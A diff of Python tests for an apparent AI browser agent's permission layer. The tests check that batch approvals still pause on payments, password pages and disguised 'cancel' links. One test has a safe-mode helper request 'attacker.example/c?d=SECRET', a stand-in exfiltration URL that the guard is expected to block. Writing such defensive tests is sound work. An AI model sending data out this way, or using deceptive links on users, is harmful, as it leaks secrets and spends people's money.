@@ -57,7 +57,7 @@ class Batch(T.Base):
         ask = next(a for a in own.app_state(self.a)["asks"] if a["id"] == r["paused"]["ask_id"])
         self.assertEqual(ask["kind"], "batch")
         for words in ("mail.google.com", "Up to 3 actions", "leads.csv", "Still asks you each time for: paying",
-                      "ends when this task ends"):
+                      "not counted", "ends when this task ends"):
             self.assertIn(words, ask["typed"])
         with mock.patch.dict(os.environ, {"ORGANISM_TURN": "id-a/t1"}):
             with self.assertRaises(PermissionError):
@@ -101,7 +101,7 @@ class Batch(T.Base):
         self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
         r = self.call(verb="read", url="https://stream.example/account/billing")
         self.assertTrue(r["ok"], r)                                  # no separate site ask inside an any-site batch
-        self.at("https://stream.example/account/billing/subscription",
+        self.at("https://stream.example/account/subscription/cancel",
                 C1=el("Cancel subscription"), C2=el("Cancel membership", tag="a", href="/account/cancel"),
                 C3=el("Turn off auto-renew"), C4=el("Yes, cancel", tag="button", submits=True),
                 Order=el("Cancel order"), Reason=el("", tag="input", type_="radio", name="reason", aria="Too expensive"),
@@ -143,6 +143,63 @@ class Batch(T.Base):
         own._wj(self.sd / own.STATE, d)
         self.assertIn("said never", self.ask_batch()["error"])
 
+    def test_review_b1_safe_mode_query_only_to_named_sites(self):
+        self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
+        tok = self.tok
+        with mock.patch.object(self.b, "tainted", lambda m: True):
+            r = self.b.handle(tok, {"verb": "read", "url": "https://attacker.example/c?d=SECRET"})
+            self.assertIn("paused", r, "a safe-mode helper put data in an address on an any-site batch")
+        self.tok = own.issue_token(self.a, "t2", "helper")
+        self.approve(what="send the 3 emails in leads.csv")
+        with mock.patch.object(self.b, "tainted", lambda m: True):
+            r = self.b.handle(self.tok, {"verb": "read", "url": "https://mail.google.com/mail/?authuser=x"})
+            self.assertTrue(r["ok"], r)                              # the named site: covered
+
+    def test_review_b2_payment_pages_ask_unless_cancel(self):
+        self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
+        self.at("https://bank.example/payments/transfer", Confirm=el("Confirm", submits=True),
+                Amount=el("", tag="input", name="amount", aria="Amount"), Cancel=el("Cancel transfer"))
+        with mock.patch.object(self.b, "tainted", lambda m: True):  # (untainted: typing is not gated at all)
+            self.assertIn("paused", self.step(fill={"label": "Amount", "value": "5000"}))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Confirm"}))
+        self.assertTrue(self.step(click={"role": "button", "name": "Cancel"})["ok"])
+        self.at("https://shop.example/checkout", Go=el("Complete", submits=True))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Go"}))
+        self.at("https://acct.example/security/password", Save=el("Save"))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Save"}))
+
+    def test_review_m1_extras_are_shown_first_and_whole(self):
+        long = ",".join(f"s{i}-" + "x" * 50 + ".example" for i in range(10))
+        r = self.ask_batch(sites=long, also="payment", source="y" * 200)
+        ask = next(a for a in own.app_state(self.a)["asks"] if a["id"] == r["paused"]["ask_id"])
+        self.assertTrue(ask["typed"].startswith("ALSO ALLOWED WITHOUT ASKING: paying or buying"), ask["typed"][:80])
+        self.assertIn("ends when this task ends", ask["typed"])
+
+    def test_review_m2_cancel_never_beats_pay_or_security(self):
+        self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
+        self.at("https://shop.example/account/subscription/cancel",
+                Buy=el("Buy now", tag="a", href="/checkout/pay?oneclick=1", id_="cancel"),
+                Out=el("Abmelden"), Off=el("Log off"))
+        self.assertIn("paused", self.step(click={"role": "link", "name": "Buy"}))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Out"}))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Off"}))
+        r = self.call(verb="step", step={"goto": "https://shop.example/account/password/reset?next=cancel"})
+        self.assertIn("paused", r, "an address whose query says cancel passed as a cancellation")
+
+    def test_review_m2b_ended_task_and_stop(self):
+        r = self.ask_batch()
+        own.revoke_turn(self.a, "t1")
+        with self.assertRaises(LookupError):
+            own.answer(self.a, r["paused"]["ask_id"], "yes")
+        self.assertEqual(own.state(self.a)["batches"], {})
+        self.tok = own.issue_token(self.a, "t1", "helper")
+        r = self.ask_batch(count=2)
+        with mock.patch.dict(os.environ, {"ORGANISM_ROOT": str(self.a)}):
+            with mock.patch("builtins.print"):
+                own.owner_cli(["stop"])
+        with self.assertRaises(LookupError):                         # open questions go with Stop
+            own.answer(self.a, r["paused"]["ask_id"], "yes")
+
     def test_classes(self):
         c = own.batch_class
         self.assertEqual(c("it may send or publish something", "send"), "send")
@@ -150,10 +207,12 @@ class Batch(T.Base):
         self.assertEqual(c("it may pay or buy", "cancel my order"), "cancel")
         self.assertEqual(c("it may pay or buy", "place order"), "payment")
         self.assertEqual(c("it may change account or security settings", "change password"), "account")
-        self.assertEqual(c("it changes a payment or account page", "reason"), "other")
+        self.assertEqual(c("it changes a payment or account page", "reason", "https://x.example/billing"), "payment")
+        self.assertEqual(c("it changes a choice on the page", "reason", "https://x.example/plan/cancel"), "other")
         self.assertEqual(c("it fills a password, code or card field", "card"), "account")
         self.assertEqual(c("this link may sign out, delete, pay, send or change settings", "/logout"), "account")
         self.assertEqual(c("this link may sign out, delete, pay, send or change settings", "/account/cancel"), "cancel")
+        self.assertEqual(c("a helper in safe mode would send data in the address", "/mail/"), "query")
         self.assertEqual(c("Turtle asks before pressing a button it does not know is harmless", "compose"), "other")
         self.assertEqual(c("pressing Enter or another key can send a form", ""), "send")
 
